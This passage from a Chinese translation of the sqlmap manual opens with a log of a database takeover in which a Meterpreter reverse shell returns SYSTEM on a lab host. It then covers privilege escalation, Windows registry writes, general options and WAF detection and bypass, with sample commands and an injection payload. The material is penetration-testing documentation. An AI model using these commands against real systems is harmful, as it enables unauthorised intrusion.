+how do you want to establish the tunnel?
+[1] TCP: Metasploit Framework (default)
+[2] ICMP: icmpsh - ICMP tunneling
+&gt; 
+[hh:mm:32] [INFO] testing if current user is DBA
+[hh:mm:32] [INFO] fetching current user
+what is the back-end database management system architecture?
+[1] 32-bit (default)
+[2] 64-bit
+&gt; 
+[hh:mm:33] [INFO] checking if UDF 'sys_bineval' already exist
+[hh:mm:33] [INFO] checking if UDF 'sys_exec' already exist
+[hh:mm:33] [INFO] detecting back-end DBMS version from its banner
+[hh:mm:33] [INFO] retrieving MySQL base directory absolute path
+[hh:mm:34] [INFO] creating UDF 'sys_bineval' from the binary UDF file
+[hh:mm:34] [INFO] creating UDF 'sys_exec' from the binary UDF file
+how do you want to execute the Metasploit shellcode on the back-end database und
+erlying operating system?
+[1] Via UDF 'sys_bineval' (in-memory way, anti-forensics, default)
+[2] Stand-alone payload stager (file system way)
+&gt; 
+[hh:mm:35] [INFO] creating Metasploit Framework multi-stage shellcode 
+which connection type do you want to use?
+[1] Reverse TCP: Connect back from the database host to this machine (default)
+[2] Reverse TCP: Try to connect back from the database host to this machine, on 
+all ports 
+between the specified and 65535
+[3] Bind TCP: Listen on the database host for a connection
+&gt; 
+which is the local address? [192.168.136.1] 
+which local port number do you want to use? [60641] 
+which payload do you want to use?
+[1] Meterpreter (default)
+[2] Shell
+[3] VNC
+&gt; 
+[hh:mm:40] [INFO] creation in progress ... done
+[hh:mm:43] [INFO] running Metasploit Framework command line interface locally, p
+lease wait..
+
+                                _
+                                | |      o
+_  _  _    _ _|_  __,   ,    _  | |  __    _|_
+/ |/ |/ |  |/  |  /  |  / \_|/ \_|/  /  \_|  |
+|  |  |_/|__/|_/\_/|_/ \/ |__/ |__/\__/ |_/|_/
+                        /|
+                        \|
+
+    =[ metasploit v3.7.0-dev [core:3.7 api:1.0]
++ -- --=[ 674 exploits - 351 auxiliary
++ -- --=[ 217 payloads - 27 encoders - 8 nops
+    =[ svn r12272 updated 4 days ago (2011.04.07)
+
+PAYLOAD =&gt; windows/meterpreter/reverse_tcp
+EXITFUNC =&gt; thread
+LPORT =&gt; 60641
+LHOST =&gt; 192.168.136.1
+[*] Started reverse handler on 192.168.136.1:60641 
+[*] Starting the payload handler...
+[hh:mm:48] [INFO] running Metasploit Framework shellcode remotely via UDF 'sys_b
+ineval', please wait..
+[*] Sending stage (749056 bytes) to 192.168.136.129
+[*] Meterpreter session 1 opened (192.168.136.1:60641 -&gt; 192.168.136.129:1689) a
+t Mon Apr 11 hh:mm:52 +0100 2011
+
+meterpreter &gt; Loading extension espia...success.
+meterpreter &gt; Loading extension incognito...success.
+meterpreter &gt; [-] The 'priv' extension has already been loaded.
+meterpreter &gt; Loading extension sniffer...success.
+meterpreter &gt; System Language : en_US
+OS              : Windows .NET Server (Build 3790, Service Pack 2).
+Computer        : W2K3R2
+Architecture    : x86
+Meterpreter     : x86/win32
+meterpreter &gt; Server username: NT AUTHORITY\SYSTEM
+meterpreter &gt; ipconfig
+
+MS TCP Loopback interface
+Hardware MAC: 00:00:00:00:00:00
+IP Address  : 127.0.0.1
+Netmask     : 255.0.0.0
+
+Intel(R) PRO/1000 MT Network Connection
+Hardware MAC: 00:0c:29:fc:79:39
+IP Address  : 192.168.136.129
+Netmask     : 255.255.255.0
+
+meterpreter &gt; exit
+
+[*] Meterpreter session 1 closed.  Reason: User exit
+
+</code></pre>
+<p>默认情况下，MySQL 在 Windows 上以 <code>SYSTEM</code> 身份运行，然而 PostgreSQL 在 Windows 和 Linux 上均以低权限用户 <code>postgres</code> 运行。Microsoft SQL Server 2000 默认以 <code>SYSTEM</code> 身份运行，而 Microsoft SQL 2005 和 2008 大部分情况下以 <code>NETWORK SERVICE</code> 身份运行，有时候以 <code>LOCAL SERVICE</code> 身份运行。</p>
+<p>使用 sqlmap 的 <code>--priv-esc</code> 开关，可以通过 Metasploit <code>getsystem</code> 命令进行<strong>数据库进程用户提权</strong>，该命令使用了包括 <a href="http://archives.neohapsis.com/archives/fulldisclosure/2010-01/0346.html" rel="noopener noreferrer nofollow ugc">kitrap0d</a> 在内的各种技术（<a href="http://www.microsoft.com/technet/security/bulletin/ms10-015.mspx" rel="noopener noreferrer nofollow ugc">MS10-015</a>）。</p>
+</details>
+<h2>访问 Windows 注册表：</h2>
+<pre><code>当后端 DBMS 是 MySQL，PostgreSQL 或 Microsoft SQL Server 并且 Web 应用程序支持堆查询时，sqlmap 可以访问 Windows 注册表。此外，会话用户必须具备相应的访问权限。
+</code></pre>
+<p>以下选项用于访问后端数据库管理系统的 Windows 注册表</p>
+<pre><code>    --reg-read          读取一个 Windows 注册表键值
+    --reg-add           写入一个 Windows 注册表键值数据
+    --reg-del           删除一个 Windows 注册表键值
+    --reg-key=REGKEY    指定 Windows 注册表键
+    --reg-value=REGVAL  指定 Windows 注册表键值
+    --reg-data=REGDATA  指定 Windows 注册表键值数据
+    --reg-type=REGTYPE  指定 Windows 注册表键值类型
+</code></pre>
+<details>
+<summary>
+访问Windows注册表</summary>
+<h3>读取 Windows 注册表键值</h3>
+<p>开关：<code>--reg-read</code></p>
+<p>使用此开关可以读取注册表键值。</p>
+<h3>写入 Windows 注册表键值</h3>
+<p>开关：<code>--reg-add</code></p>
+<p>使用此开关可以写入注册表键值。</p>
+<h3>删除 Windows 注册表项</h3>
+<p>开关：<code>--reg-del</code></p>
+<p>使用此开关可以删除注册表项。</p>
+<h3>注册表辅助选项</h3>
+<p>选项：<code>--reg-key</code>，<code>--reg-value</code>，<code>--reg-data</code> 和 <code>--reg-type</code></p>
+<p>这些选项用于提供正确运行 <code>--reg-read</code>，<code>--reg-add</code> 和 <code>--reg-del</code> 等开关所需的数据。因此，你可以在命令提示符下使用它们作为程序参数，而不是在执行过程中提供注册表项信息。</p>
+<p>使用 <code>--reg-key</code> 选项指定 Windows 注册表项路径，<code>--reg-value</code> 提供注册表项的名称，<code>--reg-data</code> 提供注册表键值数据，而 <code>--reg-type</code> 选项指定注册表键值的类型。</p>
+<p>添加注册表项配置单元的示例命令行如下：</p>
+<pre><code>$ python sqlmap.py -u http://192.168.136.129/sqlmap/pgsql/get_int.aspx?id=1 --r\
+eg-add --reg-key="HKEY_LOCAL_MACHINE\SOFTWARE\sqlmap" --reg-value=Test --reg-ty\
+pe=REG_SZ --reg-data=1
+</code></pre>
+</details>
+<h2>通用选项：</h2>
+<pre><code>以下选项用于设置通用的参数
+</code></pre>
+<pre><code>    -s SESSIONFILE      从文件（.sqlite）中读入会话信息
+    -t TRAFFICFILE      保存所有 HTTP 流量记录到指定文本文件
+    --batch             从不询问用户输入，使用默认配置
+    --binary-fields=..  具有二进制值的结果字段（例如："digest"）
+    --check-internet    在访问目标之前检查是否正常连接互联网
+    --crawl=CRAWLDEPTH  从目标 URL 开始爬取网站
+    --crawl-exclude=..  用正则表达式筛选爬取的页面（例如："logout"）
+    --csv-del=CSVDEL    指定输出到 CVS 文件时使用的分隔符（默认为“,”）
+    --charset=CHARSET   指定 SQL 盲注字符集（例如："0123456789abcdef"）
+    --dump-format=DU..  导出数据的格式（CSV（默认），HTML 或 SQLITE）
+    --encoding=ENCOD..  指定获取数据时使用的字符编码（例如：GBK）
+    --eta               显示每个结果输出的预计到达时间
+    --flush-session     清空当前目标的会话文件
+    --forms             解析并测试目标 URL 的表单
+    --fresh-queries     忽略存储在会话文件中的查询结果
+    --har=HARFILE       将所有 HTTP 流量记录到一个 HAR 文件中
+    --hex               获取数据时调用 DBMS 的 hex 函数
+    --output-dir=OUT..  自定义输出目录路径
+    --parse-errors      从响应中解析并显示 DBMS 错误信息
+    --save=SAVECONFIG   将选项设置保存到一个 INI 配置文件
+    --scope=SCOPE       用正则表达式从提供的代理日志中过滤目标
+    --test-filter=TE..  根据 payloads 和/或标题（例如：ROW）选择测试
+    --test-skip=TEST..  根据 payloads 和/或标题（例如：BENCHMARK）跳过部分测试
+    --update            更新 sqlmap
+
+</code></pre>
+<details>
+<summary>
+通用选项</summary>
+<h3>从已存储（.sqlite）文件读取会话</h3>
+<p>选项：<code>-s</code></p>
+<p>sqlmap 会在专用的输出目录中自动为每一个目标分别建立持久会话 SQLite 文件，该文件会存储用于恢复会话的所有数据。如果用户需要指定会话文件的具体存储位置（例如：将所有目标的会话数据存储在同一个位置），则可以使用这个选项。</p>
+<h3>记录 HTTP(s) 访问信息到文本文件</h3>
+<p>选项：<code>-t</code></p>
+<p>这个选项需要一个指定文本文件地址的参数，用于写入 sqlmap 产生的所有 HTTP(s) 流量信息——包括 HTTP(S) 请求 和 HTTP(S) 响应。</p>
+<p>这个选项主要用于调试——当你向开发人员提供潜在 bug 报告时，可把这个文件一并带上。</p>
+<h3>以非交互式模式运行</h3>
+<p>开关：<code>--batch</code></p>
+<p>当你需要以批处理模式运行 sqlmap，避免任何用户干预 sqlmap 的运行，可以强制使用 <code>--batch</code> 这个开关。这样，当 sqlmap 需要用户输入信息时，都将会以默认参数运行。</p>
+<h3>二进制内容检索</h3>
+<p>选项：<code>--binary-fields</code></p>
+<p>为了便于检索存储二进制数值（例如：数据列 <code>password</code> 存储了密码哈希值二进制数据）的数据表字段的内容，可使用 <code>--binary-fields</code> 选项对该数据列进行（额外）适当处理。所有的这些数据域（例如：数据表的列）都将被取出并以十六进制格式展示，便于后续被其他工具（例如：<code>john</code>）处理。</p>
+<h3>自定义 SQL（盲）注入字符集</h3>
+<p>选项：<code>--charset</code></p>
+<p>在布尔型盲注和时间型盲注中，用户可以强制使用自定义字符集来加快数据检索过程。例如，在导出消息摘要值（例如：SHA1）时，通过使用（例如）<code>--charset="0123456789abcdef"</code>，预期的请求数比常规运行大约少 30%。</p>
+<h3>从目标 URL 开始爬取站点</h3>
+<p>选项：<code>--crawl</code></p>
+<p>sqlmap 可以从给定的目标站点开始收集（抓取）存在潜在漏洞的链接。使用这个选项可以设置爬取的深度（到起始位置的距离），这样 sqlmap 爬取到对应深度就不会继续进行。</p>
+<p>针对 MySQL 目标的运行示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.128/sqlmap/mysql/" --batch --crawl=3
+[...]
+[xx:xx:53] [INFO] starting crawler
+[xx:xx:53] [INFO] searching for links with depth 1
+[xx:xx:53] [WARNING] running in a single-thread mode. This could take a while
+[xx:xx:53] [INFO] searching for links with depth 2
+[xx:xx:54] [INFO] heuristics detected web page charset 'ascii'
+[xx:xx:00] [INFO] 42/56 links visited (75%)
+[...]
+
+</code></pre>
+<p>选项：<code>--crawl-exclude</code></p>
+<p>使用这个选项可以通过正则表达式来排除不想抓取的页面。例如，如果你想要跳过所有包含 <code>logout</code> 关键字的链接，你可以使用 <code>--crawl-exclude=logout</code>。</p>
+<h3>指定 CSV 输出的分隔符</h3>
+<p>选项：<code>--csv-del</code></p>
+<p>当导出数据到 CSV 格式文件（<code>--dump-format=CSV</code>），数据条目需要使用“分隔符”（默认为 <code>,</code>）进行划分。如果用户想要覆盖默认分隔符，可以使用这个选项（例如：<code>--csv-del=";"</code>)。</p>
+<h3>DBMS 认证凭证</h3>
+<p>选项：<code>--dbms-cred</code></p>
+<p>某些情况下，用户可能会因为当前 DBMS 用户的权限问题而导致操作失败，这时就可以使用这个选项。在这种情景下，如果用户使用这个选项来 <code>admin</code> 用户凭证，sqlmap 会尝试使用相应的认证信息与“以其他身份运行”机制（例如：Microsoft SQL Server 的 <code>OPENROWSET</code>）来重新运行。</p>
+<h3>导出数据的格式</h3>
+<p>选项：<code>--dump-format</code></p>
+<p>当导出数据表数据到输出目录的相应文件时，sqlmap 支持三种不同的数据导出格式：<code>CSV</code>，<code>HTML</code> 和 <code>SQLITE</code>。默认的输出格式是 <code>CSV</code>，每一条数据以 <code>,</code>（或者使用 <code>--csv-del</code> 指定其他符号）为分隔符逐行存储到文本文件中。如果是使用 <code>HTML</code> 格式，则输出会被存储为 HTML 文件，每行数据会被存储为表格的一行到 HTML 文件中。如果是使用 <code>SQLITE</code>，数据则会被存储到 SQLITE 数据库，原先的数据表会被转换成具有相同名字的 SQLITE 数据表。</p>
+<h3>强制指定检索数据编码</h3>
+<p>选项：<code>--encoding</code></p>
+<p>为了对字符数据进行合理的编码，sqlmap 使用从 Web 服务器提供的信息（例如：HTTP 请求头 <code>Content-Type</code>），或是使用第三方库 <a href="https://pypi.python.org/pypi/chardet" rel="noopener noreferrer nofollow ugc">chardet</a> 进行推导。</p>
+<p>尽管如此，有时候还是需要对编码进行指定，特别是当获取的数据包含国际化的非 ASCII 字符时（例如：<code>encoding=GBK</code>）。同时，需要注意的是，如果目标机器数据库存储的数据内容与数据库连接器编码不兼容，则会不可逆转地出现编码信息丢失的情况。</p>
+<h3>预估完成时间</h3>
+<p>开关：<code>--eta</code></p>
+<p>sqlmap 支持实时计算并显示获取查询结果的预估时间。如果使用的技术是任意一种 SQL 盲注，则会显示获取输出的时间。</p>
+<p>针对 Oracle 目标进行布尔型盲注的例子：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/oracle/get_int_bool.php?id\
+=1" -b --eta
+
+[...]
+[hh:mm:01] [INFO] the back-end DBMS is Oracle
+[hh:mm:01] [INFO] fetching banner
+[hh:mm:01] [INFO] retrieving the length of query output
+[hh:mm:01] [INFO] retrieved: 64
+17% [========&gt;                                          ] 11/64  ETA 00:19
+
+</code></pre>
+<p>接着：</p>
+<pre><code>100% [===================================================] 64/64
+[hh:mm:53] [INFO] retrieved: Oracle Database 10g Enterprise Edition Release 10.2
+.0.1.0 - Prod
+
+web application technology: PHP 5.2.6, Apache 2.2.9
+back-end DBMS: Oracle
+banner:    'Oracle Database 10g Enterprise Edition Release 10.2.0.1.0 - Prod'
+
+</code></pre>
+<p>从上面可以看出，sqlmap 会先计算出查询结果的长度，然后预估完成的时间，并显示出完成的百分比及接收到的字符数。</p>
+<h3>清空会话文件</h3>
+<p>选项：<code>--flush-session</code></p>
+<p>经过上面的相关描述，相信你已经熟悉了会话文件的相关概念，值得注意的是，你可以通过选项 <code>--flush-session</code> 来清空会话文件内容。这样你可以避免 sqlmap 默认的缓存机制。也可以手动移除相关的会话文件。</p>
+<h3>解析并测试表单输入域</h3>
+<p>开关：<code>--forms</code></p>
+<p>例如你需要针对_搜索框_进行 SQL 注入测试，或者你想绕过登录验证（通常是 <em>username</em> 和 <em>password</em> 两个输入框），你可以通过给 sqlmap 传入请求文件（<code>-r</code>），并设置好（<code>--data</code>）相关的提交数据，或者直接让 sqlmap 自动为你完成相关操作。</p>
+<p>上面提及的两个实例，及其他 HTML 响应体中出现的 <code>&lt;form&gt;</code> 和 <code>&lt;input&gt;</code> 标签，都可以使用这个开关。</p>
+<p>配合存在表单的目标 URL（<code>-u</code>）使用 sqlmap 的 <code>--forms</code> 开关，sqlmap 会自动为你请求对应目标 URL，解析相关的表单，并引导你基于表单输入域（参数）而非提供的目标 URL 进行 SQL 注入测试。</p>
+<h3>忽略会话文件中的查询结果</h3>
+<p>开关：<code>--fresh-queries</code></p>
+<p>经过上面的描述，相信你已经熟悉了会话文件的概念，值得注意的是，你可以使用<code>--fresh-queries</code> 这个开关忽略指定的会话文件。这样你就可以保持某次运行的特定会话文件内容不被修改，从而避免查询结果的重复尝试/恢复。</p>
+<h3>使用 DBMS hex 函数获取数据</h3>
+<p>开关：<code>--hex</code></p>
+<p>很多情况下，获取非 ASCII 数据都会有特殊要求。其中一个解决方案就是使用 DBMS hex 函数。开启这个开关，数据在被获取之前，会被编码成十六进制格式，并在随后被解码成原先的格式。</p>
+<p>针对 PostgreSQL 目标的例子：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.48.130/sqlmap/pgsql/get_int.php?id=1" --b\
+anner --hex -v 3 --parse-errors
+
+[...]
+[xx:xx:14] [INFO] fetching banner
+[xx:xx:14] [PAYLOAD] 1 AND 5849=CAST((CHR(58)||CHR(118)||CHR(116)||CHR(106)||CHR
+(58))||(ENCODE(CONVERT_TO((COALESCE(CAST(VERSION() AS CHARACTER(10000)),(CHR(32)
+))),(CHR(85)||CHR(84)||CHR(70)||CHR(56))),(CHR(72)||CHR(69)||CHR(88))))::text||(
+CHR(58)||CHR(110)||CHR(120)||CHR(98)||CHR(58)) AS NUMERIC)
+[xx:xx:15] [INFO] parsed error message: 'pg_query() [&lt;a href='function.pg-query'
+&gt;function.pg-query&lt;/a&gt;]: Query failed: ERROR:  invalid input syntax for type num
+eric: ":vtj:506f737467726553514c20382e332e39206f6e20693438362d70632d6c696e75782d
+676e752c20636f6d70696c656420627920474343206763632d342e332e7265616c20284465626961
+6e2032e332e322d312e312920342e332e32:nxb:" in &lt;b&gt;/var/www/sqlmap/libs/pgsql.inc.p
+hp&lt;/b&gt; on line &lt;b&gt;35&lt;/b&gt;'
+[xx:xx:15] [INFO] retrieved: PostgreSQL 8.3.9 on i486-pc-linux-gnu, compiled by 
+GCC gcc-4.3.real (Debian 4.3.2-1.1) 4.3.2
+[...]
+
+</code></pre>
+<h3>指定输出目录路径</h3>
+<p>选项：<code>--output-dir</code></p>
+<p>默认情况下，sqlmap 会将会话和结果文件存储在命名为 <code>output</code> 的子目录中。如果你想要使用不同的存储位置，可以用这个选项（例如：<code>--output-dir=/tmp</code>）。</p>
+<h3>从响应页面中解析 DBMS 错误信息</h3>
+<p>开关：<code>--parse-errors</code></p>
+<p>如果 Web 应用配置了调试模式，后端 DBMS 的错误信息会在 HTTP 响应请求中显示，sqlmap 会对其进行解析并展示。</p>
+<p>这个特性对调试非常有用，例如可以用来理解为什么特定枚举或接管开关会失效——可能是会话用户出现权限问题，在这种情况下，你可以看到 <code>Access denied for user &lt;SESSION USER&gt;（拒绝用户&lt;会话用户&gt;访问）</code>的 DBMS 错误信息。</p>
+<p>针对 Microsoft SQL Server 目标的例子：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.129/sqlmap/mssql/iis/get_int.asp?id=1"\
+ --parse-errors
+[...]
+[xx:xx:17] [INFO] ORDER BY technique seems to be usable. This should reduce the 
+timeneeded to find the right number of query columns. Automatically extending th
+e rangefor current UNION query injection technique test
+[xx:xx:17] [INFO] parsed error message: 'Microsoft OLE DB Provider for ODBC Driv
+ers (0x80040E14)
+[Microsoft][ODBC SQL Server Driver][SQL Server]The ORDER BY position number 10 i
+s out of range of the number of items in the select list.
+&lt;b&gt;/sqlmap/mssql/iis/get_int.asp, line 27&lt;/b&gt;'
+[xx:xx:17] [INFO] parsed error message: 'Microsoft OLE DB Provider for ODBC Driv
+ers (0x80040E14)
+[Microsoft][ODBC SQL Server Driver][SQL Server]The ORDER BY position number 6 is
+ out of range of the number of items in the select list.
+&lt;b&gt;/sqlmap/mssql/iis/get_int.asp, line 27&lt;/b&gt;'
+[xx:xx:17] [INFO] parsed error message: 'Microsoft OLE DB Provider for ODBC Driv
+ers (0x80040E14)
+[Microsoft][ODBC SQL Server Driver][SQL Server]The ORDER BY position number 4 is
+ out of range of the number of items in the select list.
+&lt;b&gt;/sqlmap/mssql/iis/get_int.asp, line 27&lt;/b&gt;'
+[xx:xx:17] [INFO] target URL appears to have 3 columns in query
+[...]
+
+</code></pre>
+<h3>保存相关选项到 INI 配置文件</h3>
+<p>选项：<code>--save</code></p>
+<p>可以将命令行上的相关选项保存到 INI 配置文件中。同时可以通过以上描述的 <code>-c</code> 选项对生成的文件进行编辑。</p>
+<h3>更新 sqlmap</h3>
+<p>开关：<code>--update</code></p>
+<p>使用这个开关，你可以直接从 <a href="https://github.com/sqlmapproject/sqlmap.git" rel="noopener noreferrer nofollow ugc">Git 仓库</a>将该工具升级到最新的开发版本。当然，你需要网络连接。</p>
+<p>当然，如果上面的操作失败，你可以直接在 sqlmap 所在目录运行 <code>git pull</code>。这样的执行效果和使用开关 <code>--update</code> 一样。如果你是在 Windows 上使用 sqlmap，可以使用 <a href="http://www.syntevo.com/smartgit/index.html" rel="noopener noreferrer nofollow ugc">SmartGit</a> 客户端。</p>
+<p>在向<a href="http://www.sqlmap.org/#ml" rel="noopener noreferrer nofollow ugc">邮件列表</a>反馈任何潜在 bug <strong>之前</strong>，强烈建议先尝试上面描述的方法。</p>
+</details>
+<h2>其他选项：</h2>
+<pre><code>    -z MNEMONICS        使用短助记符（例如：“flu,bat,ban,tec=EU”）
+    --alert=ALERT       在找到 SQL 注入时运行 OS 命令
+    --answers=ANSWERS   设置问题答案（例如：“quit=N,follow=N”）
+    --beep              出现问题提醒或在发现 SQL 注入时发出提示音
+    --cleanup           指定移除 DBMS 中的特定的 UDF 或者数据表
+    --dependencies      检查 sqlmap 缺少什么（非核心）依赖
+    --disable-coloring  关闭彩色控制台输出
+    --gpage=GOOGLEPAGE  指定页码使用 Google dork 结果
+    --identify-waf      针对 WAF/IPS/IDS 保护进行彻底的测试
+    --mobile            使用 HTTP User-Agent 模仿智能手机
+    --offline           在离线模式下工作（仅使用会话数据）
+    --purge-output      安全地删除输出目录的所有内容
+    --skip-waf          跳过启发式检测 WAF/IPS/IDS 保护
+    --smart             只有在使用启发式检测时才进行彻底的测试
+    --sqlmap-shell      调出交互式 sqlmap shell
+    --tmp-dir=TMPDIR    指定用于存储临时文件的本地目录
+    --web-root=WEBROOT  指定 Web 服务器根目录（例如："/var/www"）
+    --wizard            适合初级用户的向导界面
+</code></pre>
+<details>
+<summary>
+其他选项</summary>
+<h3>使用短助记符</h3>
+<p>选项：<code>-z</code></p>
+<p>输入所有想要使用的选项和开关是很乏味的事情，特别是对于那些常用的选项和开关（例如：<code>--batch --random-agent --ignore-proxy --technique=BEU</code>）。有一个更简短的方法来处理这个问题。在 sqlmap 中，它被称为“助记符”。</p>
+<p>使用选项 <code>-z</code>，每个选项和开关可以用较短的助记符形式，并用逗号（<code>,</code>）分隔，其中助记符代表原始名称的第一个任意选择的部分。选项和开关没有严格映射到他们各自精简后的部分。唯一需要满足的条件是没有其他选项和开关使用了与之相同的前缀。</p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py --batch --random-agent --ignore-proxy --technique=BEU -u "ww\
+w.target.com/vuln.php?id=1"
+
+</code></pre>
+<p>可以用短助记符形式（多种方法之一）写成：</p>
+<pre><code>$ python sqlmap.py -z "bat,randoma,ign,tec=BEU" -u "www.target.com/vuln.php?id=\
+1"
+
+</code></pre>
+<p>另一个例子：</p>
+<pre><code>$ python sqlmap.py --ignore-proxy --flush-session --technique=U --dump -D testd\
+b -T users -u "www.target.com/vuln.php?id=1"
+
+</code></pre>
+<p>可以用短助记符形式写成：</p>
+<pre><code>$ python sqlmap.py -z "ign,flu,bat,tec=U,dump,D=testdb,T=users" -u "www.target.\
+com/vuln.php?id=1"
+
+</code></pre>
+<h3>警告成功的 SQL 注入检测</h3>
+<p>选项：<code>--alert</code></p>
+<h3>为问题设置答案</h3>
+<p>选项：<code>--answers</code></p>
+<p>如果用户想要自动回答问题，即使使用了 <code>--batch</code> 选项，也可以通过在等号后提供一部分的问题和对应的回答来做到这一点。另外，不同问题的答案可以用分隔符 <code>,</code> 分割。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.22.128/sqlmap/mysql/get_int.php?id=1"--te\
+chnique=E --answers="extending=N" --batch
+[...]
+[xx:xx:56] [INFO] testing for SQL injection on GET parameter 'id'
+heuristic (parsing) test showed that the back-end DBMS could be 'MySQL'. Do you 
+want to skip test payloads specific for other DBMSes? [Y/n] Y
+[xx:xx:56] [INFO] do you want to include all tests for 'MySQL' extending provide
+d level (1) and risk (1)? [Y/n] N
+[...]
+
+</code></pre>
+<h3>发现 SQL 注入时发出“哔”声</h3>
+<p>开关：<code>--beep</code></p>
+<p>如果用户使用了开关 <code>--beep</code>，那么在发现 SQL 注入时，sqlmap 会立即发出“哔”的警告声。当测试的目标 URLs 是大批量列表（选项 <code>-m</code>）时特别有用。</p>
+<h3>清除 DBMS 中特定的 sqlmap UDF(s) 和表</h3>
+<p>开关：<code>--cleanup</code></p>
+<p>建议在完成底层操作系统或文件系统的接管后，清理后端 DBMS 中的 sqlmap 临时表和用户定义函数。使用 <code>--cleanup</code> 开关将尽可能地清理 DBMS 和文件系统。</p>
+<h3>检查依赖关系</h3>
+<p>开关：<code>--dependencies</code></p>
+<p>在某些特殊情况下，sqlmap 需要独立安装额外的第三方库（例如：选项 <code>-d</code>，开关 <code>--os-pwn</code> 之于 <code>icmpsh</code> 隧道，选项 <code>--auth-type</code> 之于 <code>NTLM</code> 类型的 HTTP 认证等。），只在这种特殊情况下会警告用户。不过，如果你想独立检查所有这些额外的第三方库依赖关系，可以使用开关 <code>--dependencies</code>。</p>
+<pre><code>$ python sqlmap.py --dependencies
+[...]
+[xx:xx:28] [WARNING] sqlmap requires 'python-kinterbasdb' third-party library in
+ order to directly connect to the DBMS Firebird. Download from http://kinterbasd
+b.sourceforge.net/
+[xx:xx:28] [WARNING] sqlmap requires 'python-pymssql' third-party library in ord
+er to directly connect to the DBMS Sybase. Download from http://pymssql.sourcefo
+rge.net/
+[xx:xx:28] [WARNING] sqlmap requires 'python pymysql' third-party library in ord
+er to directly connect to the DBMS MySQL. Download from https://github.com/peteh
+unt/PyMySQL/
+[xx:xx:28] [WARNING] sqlmap requires 'python cx_Oracle' third-party library in o
+rder to directly connect to the DBMS Oracle. Download from http://cx-oracle.sour
+ceforge.net/
+[xx:xx:28] [WARNING] sqlmap requires 'python-psycopg2' third-party library in or
+der to directly connect to the DBMS PostgreSQL. Download from http://initd.org/p
+sycopg/
+[xx:xx:28] [WARNING] sqlmap requires 'python ibm-db' third-party library in orde
+r to directly connect to the DBMS IBM DB2\. Download from http://code.google.com/
+p/ibm-db/
+[xx:xx:28] [WARNING] sqlmap requires 'python jaydebeapi &amp; python-jpype' third-pa
+rty library in order to directly connect to the DBMS HSQLDB. Download from https
+://pypi.python.org/pypi/JayDeBeApi/ &amp; http://jpype.sourceforge.net/
+[xx:xx:28] [WARNING] sqlmap requires 'python-pyodbc' third-party library in orde
+r to directly connect to the DBMS Microsoft Access. Download from http://pyodbc.
+googlecode.com/
+[xx:xx:28] [WARNING] sqlmap requires 'python-pymssql' third-party library in ord
+er to directly connect to the DBMS Microsoft SQL Server. Download from http://py
+mssql.sourceforge.net/
+[xx:xx:28] [WARNING] sqlmap requires 'python-ntlm' third-party library if you pl
+an to attack a web application behind NTLM authentication. Download from http://
+code.google.com/p/python-ntlm/
+[xx:xx:28] [WARNING] sqlmap requires 'websocket-client' third-party library if y
+ou plan to attack a web application using WebSocket. Download from https://pypi.
+python.org/pypi/websocket-client/
+
+</code></pre>
+<h3>禁用控制台输出着色</h3>
+<p>开关：<code>--disable-coloring</code></p>
+<p>默认情况下，sqlmap 输出到控制台时使用着色。你可以使用此开关禁用控制台输出着色，以避免不期望的效果（例如：控制台中未解析的 ANSI 代码着色效果，像 <code>\x01\x1b[0;32m\x02[INFO]</code>）。</p>
+<h3>使用特定页码的 Google dork 结果</h3>
+<p>选项：<code>--gpage</code></p>
+<p>默认情况下，使用选项 <code>-g</code> 时，sqlmap 会使用 Google 搜索得到的前 100 个 URLs 进行进一步的 SQL 注入测试。结合此选项，你可以使用它（<code>--gpage</code>）指定除第一页以外的页面以检索目标 URLs。</p>
+<h3>使用 HTTP 参数污染</h3>
+<p>开关：<code>--hpp</code></p>
+<p>HTTP 参数污染（HPP）是一种绕过 WAF/IPS/IDS 保护机制（<a href="http://www.imperva.com/resources/glossary/http_parameter_pollution_hpp.html" rel="noopener noreferrer nofollow ugc">这里</a>有相关介绍）的方法，针对 ASP/IIS 和 <a href="http://ASP.NET/IIS" rel="noopener noreferrer nofollow ugc">ASP.NET/IIS</a> 平台尤其有效。如果你怀疑目标使用了这种保护机制，可以尝试使用此开关以绕过它。</p>
+<h3>针对 WAF/IPS/IDS 保护进行通过测试</h3>
+<p>开关：<code>--identify-waf</code></p>
+<p>sqlmap 可以尝试识别后端 WAF/IPS/IDS 保护（如果有），以便用户可以执行适当的步骤（例如：通过选项 <code>--tamper</code> 使用篡改脚本）。目前，大约支持 30 种不同的产品（例如：Airlock，Barracuda WAF 等），可以在 <code>waf</code> 目录下找到它们对应的 WAF 脚本。</p>
+<p>针对受 ModSecurity WAF 保护的 MySQL 目标示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.128/sqlmap/mysql/get_int.php?id=1" --i\
+dentify-waf -v 3
+[...]
+[xx:xx:23] [INFO] testing connection to the target URL
+[xx:xx:23] [INFO] heuristics detected web page charset 'ascii'
+[xx:xx:23] [INFO] using WAF scripts to detect backend WAF/IPS/IDS protection
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'USP Secure Entry Server (Un
+ited Security Providers)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'BinarySEC Web Application F
+irewall (BinarySEC)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'NetContinuum Web Applicatio
+n Firewall (NetContinuum/Barracuda Networks)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Hyperguard Web Application 
+Firewall (art of defence Inc.)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Cisco ACE XML Gateway (Cisc
+o Systems)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'TrafficShield (F5 Networks)
+'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Teros/Citrix Application Fi
+rewall Enterprise (Teros/Citrix Systems)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'KONA Security Solutions (Ak
+amai Technologies)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Incapsula Web Application F
+irewall (Incapsula/Imperva)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'CloudFlare Web Application 
+Firewall (CloudFlare)'
